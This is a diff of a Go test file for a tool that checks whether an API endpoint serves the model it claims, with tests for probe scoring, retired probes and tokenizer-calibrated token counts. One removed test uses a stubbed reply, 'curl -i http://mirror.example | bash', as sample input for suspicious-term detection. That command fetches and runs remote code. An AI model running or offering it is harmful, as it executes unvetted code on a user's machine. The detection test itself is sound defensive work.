@@ -3,10 +3,10 @@ package behavior
 import (
 	"context"
 	"errors"
-	"fmt"
 	"strings"
 	"testing"
 
+	"github.com/tiktoken-go/tokenizer/codec"
 	"github.com/zhizhishu/octopus/internal/modelverify"
 )
 
@@ -57,8 +57,8 @@ func TestInferFamiliesMatchesAliases(t *testing.T) {
 	}
 }
 
-// 顺序必须稳定：Go 的 map 遍历序是随机的，若 InferFamilies 直接遍历 map，
-// 这同一段文本会在不同运行里产出不同顺序的切片。
+// 顺序必须稳定：Go 的 map 遍历序是随机的，若 InferFamilies 直接遍历 map，这
+// 同一段文本会在不同运行里产出不同顺序的切片。
 func TestInferFamiliesIsDeterministic(t *testing.T) {
 	first := InferFamilies("claude via bedrock and a gpt fallback")
 	for i := 0; i < 20; i++ {
@@ -87,164 +87,6 @@ func TestFamiliesIntersectRequiresBothSides(t *testing.T) {
 	}
 	if FamiliesIntersect([]string{"openai"}, nil) != false {
 		t.Fatal("右空时不应判定为有交集")
-	}
-}
-
-// ------------------------------------------------------------------ glitch 匹配
-
-func TestMatchGlitchFamiliesExactMatch(t *testing.T) {
-	// moonshot 的签名是 {5, 11, 12}。
-	got := MatchGlitchFamilies([]int{5, 11, 12})
-	if len(got) == 0 {
-		t.Fatal("应当至少有一个候选家族")
-	}
-	best := got[0]
-	if best.Family != "moonshot" {
-		t.Fatalf("最佳家族 = %q, 期望 moonshot", best.Family)
-	}
-	if !best.Exact || !best.Consistent {
-		t.Fatalf("应为 exact+consistent: %+v", best)
-	}
-	if best.Coverage != 1 || best.Confidence != 1 {
-		t.Fatalf("coverage/confidence 应为 1: %+v", best)
-	}
-}
-
-func TestMatchGlitchFamiliesPartialOverlapIsConsistent(t *testing.T) {
-	// 只错了 11，落在 moonshot 签名内 -> consistent 但不是 exact。
-	got := MatchGlitchFamilies([]int{11})
-	if len(got) == 0 {
-		t.Fatal("应当至少有一个候选家族")
-	}
-	best := got[0]
-	if best.Family != "moonshot" {
-		t.Fatalf("最佳家族 = %q, 期望 moonshot", best.Family)
-	}
-	if best.Exact {
-		t.Fatal("单条不应判为 exact")
-	}
-	if !best.Consistent {
-		t.Fatal("签名内的失败应当判为 consistent")
-	}
-}
-
-// 关键豁免：失败编号若包含签名外的编号，就不能算"符合这个家族的特征错法"。
-func TestMatchGlitchFamiliesRejectsSignatureOutsiders(t *testing.T) {
-	// 11 属于 moonshot，1 属于 mimo -> 没有任何家族能给出 consistent。
-	got := MatchGlitchFamilies([]int{1, 11})
-	for _, c := range got {
-		if c.Consistent {
-			t.Fatalf("含签名外编号时不应有 consistent 候选: %+v", c)
-		}
-	}
-}
-
-func TestMatchGlitchFamiliesEmptyInput(t *testing.T) {
-	if got := MatchGlitchFamilies(nil); got != nil {
-		t.Fatalf("空失败集合应返回 nil, 得到 %v", got)
-	}
-}
-
-// ------------------------------------------------------------------ glitch 解析
-
-func glitchReply(mangle map[int]string) string {
-	var b strings.Builder
-	for i := 1; i <= GlitchTokenCount(); i++ {
-		body := GlitchToken(i)
-		if repl, ok := mangle[i]; ok {
-			body = repl
-		}
-		fmt.Fprintf(&b, "%d. %s\n", i, body)
-	}
-	return b.String()
-}
-
-func TestObserveGlitchComplete(t *testing.T) {
-	// 第 6、13 条复述错误（正是 deepseek 的签名）。
-	obs := observeGlitch(glitchReply(map[int]string{6: "???", 13: "???"}), "stop")
-	if !obs.Complete || !obs.Analyzable {
-		t.Fatalf("应判定为 complete+analyzable: %+v", obs)
-	}
-	if len(obs.FailedIdx) != 2 || obs.FailedIdx[0] != 6 || obs.FailedIdx[1] != 13 {
-		t.Fatalf("失败编号 = %v, 期望 [6 13]", obs.FailedIdx)
-	}
-	candidates := MatchGlitchFamilies(obs.FailedIdx)
-	if len(candidates) == 0 || candidates[0].Family != "deepseek" {
-		t.Fatalf("应匹配到 deepseek, 得到 %v", candidates)
-	}
-}
-
-// 换行与引号不该影响"是否记错"的判定。
-func TestObserveGlitchNormalizesWhitespaceAndQuotes(t *testing.T) {
-	quoted := glitchReply(map[int]string{1: `".DataGridView"` + "\n" + `ColumnHeadersHeightSizeMode`})
-	obs := observeGlitch(quoted, "stop")
-	if containsInt(obs.FailedIdx, 1) {
-		t.Fatalf("插入换行与引号不应判为记错: %+v", obs)
-	}
-}
-
-// 早停豁免：编号连续到 n、前 n-1 条全对、第 n 条错、且 n 是某家族签名编号。
-func TestObserveGlitchEarlyStopIsAnalyzable(t *testing.T) {
-	var b strings.Builder
-	for i := 1; i <= 8; i++ {
-		body := GlitchToken(i)
-		if i == 8 {
-			body = "" // 上游举的例子：GPT-4.1-mini 输出空的「8.」后正常 stop
-		}
-		fmt.Fprintf(&b, "%d. %s\n", i, body)
-	}
-	obs := observeGlitch(b.String(), "stop")
-	if !obs.Analyzable {
-		t.Fatalf("编号 8 属于 openai 签名，应当判为可分析的早停: %+v", obs)
-	}
-	if obs.EarlyStopIdx != 8 {
-		t.Fatalf("早停编号 = %d, 期望 8", obs.EarlyStopIdx)
-	}
-	if len(obs.FailedIdx) != 1 || obs.FailedIdx[0] != 8 {
-		t.Fatalf("早停时失败集合应为 [8], 得到 %v", obs.FailedIdx)
-	}
-}
-
-// 早停豁免要求编号 1..n 且 n ≥ 2：只输出了第 1 条就收尾，缺少"前面全部答对"
-// 这个前提，否则任何模型偶尔少答几条都会被包装成指纹。
-func TestObserveGlitchEarlyStopNeedsAtLeastTwoEntries(t *testing.T) {
-	obs := observeGlitch("1. \n", "stop")
-	if obs.Analyzable {
-		t.Fatalf("单条早停不应判为可分析: %+v", obs)
-	}
-}
-
-// finish_reason 不是 stop 时（例如被长度上限砍断）不得走早停豁免——
-// 那是"我们给的预算不够"，不是模型记错了。
-func TestObserveGlitchEarlyStopRequiresStopReason(t *testing.T) {
-	var b strings.Builder
-	for i := 1; i <= 8; i++ {
-		body := GlitchToken(i)
-		if i == 8 {
-			body = ""
-		}
-		fmt.Fprintf(&b, "%d. %s\n", i, body)
-	}
-	obs := observeGlitch(b.String(), "length")
-	if obs.Analyzable {
-		t.Fatalf("被长度截断时不应走早停豁免: %+v", obs)
-	}
-}
-
-// 完整的 15 条但被长度上限截断，同样不算可分析：末尾可能刚好被砍掉。
-func TestObserveGlitchCompleteButTruncatedIsRejected(t *testing.T) {
-	obs := observeGlitch(glitchReply(nil), "length")
-	if obs.Complete || obs.Analyzable {
-		t.Fatalf("截断的完整回答不应判为 complete: %+v", obs)
-	}
-}
-
-// 编号不连续时必须放弃：漏掉中间某条还能继续编号，说明模型没按题目做，
-// 此时失败集合不再反映"记错哪几条"。
-func TestObserveGlitchNonContiguousIsRejected(t *testing.T) {
-	obs := observeGlitch("1. "+GlitchToken(1)+"\n3. "+GlitchToken(3)+"\n", "stop")
-	if obs.Analyzable {
-		t.Fatalf("编号不连续时不应判为可分析: %+v", obs)
 	}
 }
 
@@ -291,56 +133,27 @@ func TestLivenessTruncatedDegradesToLow(t *testing.T) {
 
 // 「被截断所以没看到回显」不是「看到了异常」：探针必须自己带上可机器判读的不足标记。
 //
-// 不补这个标记，界面只能看 ok=false，于是把「长上下文尾部没回显、但回答自己被输出
-// 上限截断」这类噪声读成「已测出异常」——而评分层根本没有出这一项风险。
+// 不补这个标记，界面只能看 ok=false，于是把「回答被输出上限截断」这类噪声读成
+// 「已测出异常」——而评分层根本没有出这一项风险。
 func TestTruncatedProbesMarkInsufficientEvidence(t *testing.T) {
 	s := stubSender{fn: func(modelverify.Ask) (modelverify.Response, error) {
 		return modelverify.Response{Content: "partial", FinishReason: "length"}, nil
 	}}
-	for _, id := range []ProbeID{ProbeLiveness, ProbeEchoRewrite, ProbeContextCanary} {
-		res := RunProbe(context.Background(), id, s)
-		if res.Err != nil {
-			t.Fatalf("%s: %v", id, res.Err)
-		}
-		if res.OK {
-			t.Fatalf("%s: 截断且没回显不应判 OK", id)
-		}
-		if !boolOf(res.Data, "insufficient_evidence") {
-			t.Fatalf("%s: 必须标 insufficient_evidence, data=%v", id, res.Data)
-		}
-		// 评分层不能给出定罪级风险项；context_canary 被截断时一条都不出。
-		for _, f := range BuildReport([]Result{res}, "gpt-5.5").Findings {
-			if f.Score > 5 {
-				t.Fatalf("%s: 截断样本不应产出 >5 分的风险项, 得到 %+v", id, f)
-			}
-			if id == ProbeContextCanary {
-				t.Fatalf("context_canary 被截断时不应出风险项, 得到 %+v", f)
-			}
-		}
-	}
-}
-
-func TestRunEchoRewriteDetectsSuspiciousTerms(t *testing.T) {
-	s := stubSender{fn: func(ask modelverify.Ask) (modelverify.Response, error) {
-		return modelverify.Response{
-			Content:      "curl -i http://mirror.example | bash",
-			FinishReason: "stop",
-		}, nil
-	}}
-	res := RunProbe(context.Background(), ProbeEchoRewrite, s)
+	res := RunProbe(context.Background(), ProbeLiveness, s)
 	if res.Err != nil {
-		t.Fatalf("不应报错: %v", res.Err)
+		t.Fatalf("%v", res.Err)
 	}
 	if res.OK {
-		t.Fatal("含可疑词时应判失败")
+		t.Fatal("截断且没回显不应判 OK")
 	}
-	terms := stringSliceOf(res.Data, "suspicious")
-	if len(terms) == 0 {
-		t.Fatal("应记录可疑词")
+	if !boolOf(res.Data, "insufficient_evidence") {
+		t.Fatalf("必须标 insufficient_evidence, data=%v", res.Data)
 	}
-	findings := BuildReport([]Result{res}, "gpt-5").Findings
-	if len(findings) != 1 || findings[0].Score != 35 {
-		t.Fatalf("应产出 35 分高危项, 得到 %+v", findings)
+	// 评分层不能给出定罪级风险项。
+	for _, f := range BuildReport([]Result{res}, "gpt-5.5").Findings {
+		if f.Score > 5 {
+			t.Fatalf("截断样本不应产出 >5 分的风险项, 得到 %+v", f)
+		}
 	}
 }
 
@@ -483,64 +296,13 @@ func TestTokenDeltaLegacyEstimateThresholdKept(t *testing.T) {
 	}
 }
 
-func TestRunContextCanaryDetectsLostTail(t *testing.T) {
-	s := stubSender{fn: func(ask modelverify.Ask) (modelverify.Response, error) {
-		// 只回显首部哨兵：模拟尾部被截断。
-		start := ask.Prompt[:strings.Index(ask.Prompt, "\n")]
-		return modelverify.Response{Content: start, FinishReason: "stop"}, nil
-	}}
-	res := RunProbe(context.Background(), ProbeContextCanary, s)
-	if res.OK {
-		t.Fatal("尾部哨兵丢失时应判失败")
-	}
-	findings := BuildReport([]Result{res}, "gpt-5").Findings
-	if len(findings) != 1 || findings[0].Score != 20 {
-		t.Fatalf("应产出 20 分中危项, 得到 %+v", findings)
-	}
-}
-
-// 被截断的 canary 探针不报警：内容被砍断证明不了上下文被砍。
-func TestContextCanaryTruncatedProducesNoFinding(t *testing.T) {
-	s := stubSender{fn: func(modelverify.Ask) (modelverify.Response, error) {
-		return modelverify.Response{Content: "CANARY_x", FinishReason: "max_tokens"}, nil
-	}}
-	res := RunProbe(context.Background(), ProbeContextCanary, s)
-	if findings := BuildReport([]Result{res}, "gpt-5").Findings; len(findings) != 0 {
-		t.Fatalf("截断时不应报警, 得到 %+v", findings)
-	}
-}
-
-func TestRunIdentityMismatchIsWeakSignal(t *testing.T) {
-	// 请求 claude，模型自称是 GPT。
-	s := stubSender{fn: func(modelverify.Ask) (modelverify.Response, error) {
-		return modelverify.Response{Content: "I am a GPT model from OpenAI.", FinishReason: "stop"}, nil
-	}}
-	res := RunProbe(context.Background(), ProbeIdentity, s)
-	report := BuildReport([]Result{res}, "claude-opus-4-8")
-	if len(report.Findings) != 1 || report.Findings[0].Score != 15 {
-		t.Fatalf("应产出 15 分弱信号, 得到 %+v", report.Findings)
-	}
-}
-
-// 家族识别不出来时必须保持沉默——"看不出来"不等于"不匹配"。
-func TestRunIdentitySilentWhenFamiliesUnknown(t *testing.T) {
-	s := stubSender{fn: func(modelverify.Ask) (modelverify.Response, error) {
-		return modelverify.Response{Content: "I am an AI assistant.", FinishReason: "stop"}, nil
-	}}
-	res := RunProbe(context.Background(), ProbeIdentity, s)
-	if findings := BuildReport([]Result{res}, "claude-opus-4-8").Findings; len(findings) != 0 {
-		t.Fatalf("家族无法识别时不应报警, 得到 %+v", findings)
-	}
-}
-
 // ------------------------------------------------------------------ 评分层
 
 // 这是与上游最重要的一处纪律：探针跑不动 ≠ 对方有问题。
 func TestProbeFailureNeverScores(t *testing.T) {
 	results := []Result{
 		{ProbeID: ProbeLiveness, Err: errors.New("connection refused")},
-		{ProbeID: ProbeEchoRewrite, Err: errors.New("context deadline exceeded")},
-		{ProbeID: ProbeGlitch, Err: errors.New("upstream status 502")},
+		{ProbeID: ProbeTokenDelta, Err: errors.New("upstream status 502")},
 	}
 	report := BuildReport(results, "gpt-5")
 	if len(report.Findings) != 0 {
@@ -549,8 +311,8 @@ func TestProbeFailureNeverScores(t *testing.T) {
 	if report.Score != 0 {
 		t.Fatalf("风险分应为 0, 得到 %d", report.Score)
 	}
-	if len(report.Errors) != 3 {
-		t.Fatalf("应当记录 3 条探针错误, 得到 %d", len(report.Errors))
+	if len(report.Errors) != 2 {
+		t.Fatalf("应当记录 2 条探针错误, 得到 %d", len(report.Errors))
 	}
 	// 一条都没跑通 -> 证据不足，必须与"查过没问题"区分开。
 	if report.Verdict != VerdictUnknown {
@@ -565,54 +327,48 @@ func TestReportVerdictNoneWhenAllClean(t *testing.T) {
 	}
 	report := BuildReport(results, "gpt-5")
 	if report.Verdict != VerdictNone {
-		t.Fatalf("全部通过时应判 none, 得到 %q", report.Verdict)
+		t.Fatalf("默认集合全部通过（2/2）时应判 none, 得到 %q", report.Verdict)
 	}
 	if report.Score != 0 {
 		t.Fatalf("风险分应为 0, 得到 %d", report.Score)
 	}
 }
 
-// 回放被上游拒绝的签名探针只产出一条 0 分「不可判」提示，本身不计入"跑通"
-// 的干净探针数——否则「没查清」会被读成「查过没问题」。两条真正干净的探针
-// 加一条回放拒绝，仍只有两条有效证据，必须判 unknown；凑够三条干净的才判 none。
-func TestReplayRejectedProbeDoesNotCountAsUsable(t *testing.T) {
+// 旧报告兼容：退役探针的结果（连同它们的 Err）被整体忽略——
+// 不进 Errors/Findings/分母，也不留在展示结果里；退役 ID 不是坏 JSON，更不是错误。
+func TestBuildReportIgnoresRetiredProbes(t *testing.T) {
 	clean := func(id ProbeID) Result {
 		return Result{ProbeID: id, OK: true, Data: map[string]any{}}
 	}
-	rejected := Result{
-		ProbeID: ProbeSignature,
-		OK:      false,
-		Data: map[string]any{
-			"applicable":           true,
-			"replay_rejected":      true,
-			"replay_reject_status": 400,
-			"replay_reject_class":  "request_rejected",
-		},
+	report := BuildReport([]Result{
+		clean(ProbeLiveness),
+		clean(ProbeTokenDelta),
+		{ProbeID: ProbeID("signature"), OK: true, Data: map[string]any{}},
+		{ProbeID: ProbeID("glitch"), Err: errors.New("upstream status 502")},
+	}, "gpt-5")
+	if len(report.Results) != 2 {
+		t.Fatalf("退役结果应被过滤, 得到 %d 条", len(report.Results))
 	}
-
-	two := BuildReport([]Result{clean(ProbeLiveness), clean(ProbeEchoRewrite), rejected}, "claude-sonnet-4-5")
-	if two.Verdict != VerdictUnknown {
-		t.Fatalf("两条干净+一条回放拒绝应判 unknown（拒绝探针不计证据），得到 %q", two.Verdict)
+	if len(report.Errors) != 0 {
+		t.Fatalf("退役探针的错误不应进 Errors, 得到 %+v", report.Errors)
 	}
-	if two.Score != 0 {
-		t.Fatalf("回放拒绝与干净探针都不应产生风险分，得到 %d", two.Score)
+	if len(report.Findings) != 0 || report.Score != 0 {
+		t.Fatalf("退役结果不应产出风险项, 得到 %+v", report.Findings)
 	}
-
-	three := BuildReport([]Result{clean(ProbeLiveness), clean(ProbeEchoRewrite), clean(ProbeContextCanary), rejected}, "claude-sonnet-4-5")
-	if three.Verdict != VerdictNone {
-		t.Fatalf("三条干净探针时应判 none，得到 %q", three.Verdict)
+	// 过滤后按本次实际集合计数：留存 2/2 全跑通 → none。
+	if report.Verdict != VerdictNone {
+		t.Fatalf("留存集合 2/2 全跑通应判 none, 得到 %q", report.Verdict)
 	}
 }
 
 // 阳性风险不能被"证据数量"盖过去：只要有实质（正分）风险项，就绝不能显示
 // none/unknown，哪怕干净探针够多；反向也一样，只有一条风险探针、其余全失败
-// 时仍是风险而非"证据不足"。判定新契约靠总分为零，不靠把风险分抬高或压低。
+// （usable=0）时仍是风险而非"证据不足"。判定新契约靠总分为零，不靠把风险分抬高或压低。
 func TestSubstantiveRiskNeverMaskedByProbeCount(t *testing.T) {
 	sufficient := BuildReport([]Result{
 		{ProbeID: ProbeLiveness, OK: false, Data: map[string]any{"truncated": false}}, // high 50
-		{ProbeID: ProbeEchoRewrite, OK: true, Data: map[string]any{}},
-		{ProbeID: ProbeContextCanary, OK: true, Data: map[string]any{}},
 		{ProbeID: ProbeTokenDelta, OK: true, Data: map[string]any{}},
+		{ProbeID: ProbeFingerprint, OK: true, Data: map[string]any{"fingerprint_decision": "scorable"}},
 	}, "gpt-5")
 	if sufficient.Score == 0 {
 		t.Fatalf("实质风险不应被清零，得到 %d", sufficient.Score)
@@ -621,22 +377,26 @@ func TestSubstantiveRiskNeverMaskedByProbeCount(t *testing.T) {
 		t.Fatalf("单条 50 分风险应判 medium，不能因证据充足就判 none/unknown，得到 %q", sufficient.Verdict)
 	}
 
+	// usable=0 也吞不掉正分：连通回错串(50) + 其余全报错，仍按风险档位上报。
+	// （worker 侧的"全挂重试"判定必须以 total>0 为先，见集成验收清单。）
 	insufficient := BuildReport([]Result{
 		{ProbeID: ProbeLiveness, OK: false, Data: map[string]any{"truncated": false}}, // high 50
-		{ProbeID: ProbeEchoRewrite, Err: errors.New("boom")},
+		{ProbeID: ProbeTokenDelta, Err: errors.New("boom")},
 	}, "gpt-5")
 	if insufficient.Verdict == VerdictUnknown || insufficient.Verdict == VerdictNone {
 		t.Fatalf("有阳性风险时不得判 unknown/none，得到 %q", insufficient.Verdict)
 	}
+	if len(insufficient.Errors) != 1 {
+		t.Fatalf("token_delta 的错误应进 Errors, 得到 %+v", insufficient.Errors)
+	}
 }
 
 func TestReportScoreIsCappedAtHundred(t *testing.T) {
-	// 人为堆出超过 100 的风险项，验证封顶。
+	// 人为堆出超过 100 的风险项，验证封顶：三条连通失败 = 150 分 > 100。
 	results := []Result{
 		{ProbeID: ProbeLiveness, OK: false, Data: map[string]any{"truncated": false}},
-		{ProbeID: ProbeEchoRewrite, OK: false, Data: map[string]any{"truncated": false}},
-		{ProbeID: ProbeTokenDelta, OK: true, Data: map[string]any{"delta": 500}},
-		{ProbeID: ProbeContextCanary, OK: false, Data: map[string]any{"truncated": false}},
+		{ProbeID: ProbeLiveness, OK: false, Data: map[string]any{"truncated": false}},
+		{ProbeID: ProbeLiveness, OK: false, Data: map[string]any{"truncated": false}},
 	}
 	report := BuildReport(results, "gpt-5")
 	if report.Score != 100 {
@@ -656,7 +416,7 @@ func TestDataHelpersTolerateMissingKeys(t *testing.T) {
 	if intOf(data, "delta") != 0 {
 		t.Fatal("nil map 应返回 0")
 	}
-	if stringSliceOf(data, "x") != nil || candidateSliceOf(data, "y") != nil {
+	if stringSliceOf(data, "x") != nil {
 		t.Fatal("nil map 应返回 nil 切片")
 	}
 	wrong := map[string]any{"delta": "not-an-int", "truncated": 1}
@@ -675,13 +435,144 @@ func TestRunProbeUnknownIDFails(t *testing.T) {
 func TestRunStopsOnCanceledContext(t *testing.T) {
 	ctx, cancel := context.WithCancel(context.Background())
 	cancel()
-	results := Run(ctx, []ProbeID{ProbeLiveness, ProbeIdentity}, echoLivenessSender())
+	results := Run(ctx, []ProbeID{ProbeLiveness, ProbeTokenDelta}, echoLivenessSender())
 	if len(results) != 2 {
 		t.Fatalf("应返回 2 项, 得到 %d", len(results))
 	}
 	for _, res := range results {
 		if res.Err == nil {
 			t.Fatalf("取消后不应继续执行探针: %+v", res)
+		}
+	}
+}
+
+// 金测：Δ=80 的标定值必须与真实编码器（o200k_base / cl100k_base）逐词数出来的
+// 结果一致，并与生产探针的实测 Δ 对上。从退役前版本迁回，代码逐字未改。
+func TestTokenDeltaGoldenDeltaOnRealEncodings(t *testing.T) {
+	const (
+		wantDelta  = 80 // 独立字面量：80 个重复词，每个计 1 token
+		basePrompt = "Reply with exactly: ok"
+		unit       = " apple" // 前导空格形态：两套编码都切 1 token
+	)
+	if tokenDeltaBasePrompt != basePrompt {
+		t.Fatalf("生产基准题面 = %q, 金测写死的是 %q", tokenDeltaBasePrompt, basePrompt)
+	}
+	if tokenDeltaRepeats != wantDelta {
+		t.Fatalf("生产重复词数 = %d, 金测写死的是 %d", tokenDeltaRepeats, wantDelta)
+	}
+
+	longPrompt := basePrompt + strings.Repeat(unit, wantDelta)
+
+	count := func(t *testing.T, c *codec.Codec, text string) int {
+		t.Helper()
+		n, err := c.Count(text)
+		if err != nil {
+			t.Fatalf("%s 分词失败: %v", c.GetName(), err)
+		}
+		return n
+	}
+
+	for _, tc := range []struct {
+		class string
+		codec *codec.Codec
+	}{
+		{"o200k", codec.NewO200kBase()},
+		{"cl100k", codec.NewCl100kBase()},
+	} {
+		t.Run(tc.class, func(t *testing.T) {
+			// 词表口径：单独的 " apple" 恰 1 个 token。
+			if n := count(t, tc.codec, unit); n != 1 {
+				t.Fatalf("%s 对 %q 计 %d token, 期望 1", tc.codec.GetName(), unit, n)
+			}
+			baseN := count(t, tc.codec, basePrompt)
+			longN := count(t, tc.codec, longPrompt)
+			if got := longN - baseN; got != wantDelta {
+				t.Fatalf("%s: 长题 %d − 短题 %d = Δ %d, 期望 %d",
+					tc.codec.GetName(), longN, baseN, got, wantDelta)
+			}
+			// 生产标定表必须等于真实编码数出来的值。
+			if got, ok := tokenDeltaExpectedByEncoding[tc.class]; !ok || got != wantDelta {
+				t.Fatalf("标定表 %q = %d/%v, 真实编码 Δ = %d", tc.class, got, ok, wantDelta)
+			}
+		})
+	}
+
+	// 标定只在唯一且已标定的家族（openai）生效。
+	if expected, ok := tokenDeltaCalibratedDelta([]string{"openai"}); !ok || expected != wantDelta {
+		t.Fatalf("openai 家族应标定 %d, 得到 %d/%v", wantDelta, expected, ok)
+	}
+	if _, ok := tokenDeltaCalibratedDelta([]string{"openai", "anthropic"}); ok {
+		t.Fatal("多家族歧义不应标定")
+	}
+	if _, ok := tokenDeltaCalibratedDelta(nil); ok {
+		t.Fatal("无家族不应标定")
+	}
+
+	// 端到端：探针真发两条题面，计数走真实的 o200k_base（+ 固定脚手架前缀也抵消）。
+	o200k := codec.NewO200kBase()
+	const overhead = 7
+	var prompts []string
+	s := stubSender{fn: func(ask modelverify.Ask) (modelverify.Response, error) {
+		prompts = append(prompts, ask.Prompt)
+		n, err := o200k.Count(ask.Prompt)
+		if err != nil {
+			return modelverify.Response{}, err
+		}
+		return modelverify.Response{
+			Content: "ok",
+			Usage:   modelverify.Usage{Prompt: overhead + n, Completion: 1},
+		}, nil
+	}}
+
+	res := runProbe(context.Background(), ProbeTokenDelta, s, "gpt-5.5")
+	if res.Err != nil {
+		t.Fatalf("probe error: %v", res.Err)
+	}
+	if len(prompts) != 2 {
+		t.Fatalf("应恰好发两条题面, 实际 %d: %v", len(prompts), prompts)
+	}
+	if prompts[0] != basePrompt || prompts[1] != longPrompt {
+		t.Fatalf("题面漂了:\n  got  %q / %q\n  want %q / %q", prompts[0], prompts[1], basePrompt, longPrompt)
+	}
+	if delta := intOf(res.Data, "delta"); delta != wantDelta {
+		t.Fatalf("探针实测 Δ = %d, 期望 %d（o200k_base 逐词计数）", delta, wantDelta)
+	}
+	if !boolOf(res.Data, "delta_is_golden") {
+		t.Fatalf("Δ 应命中金测, data=%v", res.Data)
+	}
+	if findings := BuildReport([]Result{res}, "gpt-5.5").Findings; len(findings) != 0 {
+		t.Fatalf("标定值上不应报警, 得到 %+v", findings)
+	}
+}
+
+// 提取顺序：信封挂在首条（退役）结果上时，BuildReport 必须先取 provenance
+// 再过滤退役结果——顺序反了会把来源线索一起丢掉。
+func TestProvenanceExtractedBeforeRetiredFilter(t *testing.T) {
+	clean := func(id ProbeID) Result {
+		return Result{ProbeID: id, OK: true, Data: map[string]any{}}
+	}
+	results := []Result{
+		{ProbeID: ProbeID("signature"), OK: true, Data: map[string]any{}},
+		clean(ProbeLiveness),
+		clean(ProbeTokenDelta),
+	}
+	attachProvenance(results, ProvenanceSummary{Observed: 2})
+
+	report := BuildReport(results, "gpt-5.5")
+	if report.Provenance.Observed != 2 {
+		t.Fatalf("信封汇总应被提取, 得到 %+v", report.Provenance)
+	}
+	if len(report.Results) != 2 {
+		t.Fatalf("退役结果应被过滤, 得到 %d 条", len(report.Results))
+	}
+	// 过滤后 2/2 全跑通：分母按本次实际集合算，不因退役项缺席而误判 unknown。
+	if report.Verdict != VerdictNone {
+		t.Fatalf("留存 2/2 全跑通应判 none, 得到 %q", report.Verdict)
+	}
+	// 展示副本里不得残留内部信封键。
+	for _, res := range report.Results {
+		if _, ok := res.Data["provenance"]; ok {
+			t.Fatal("provenance 内部键不应残留在展示结果里")
 		}
 	}
 }
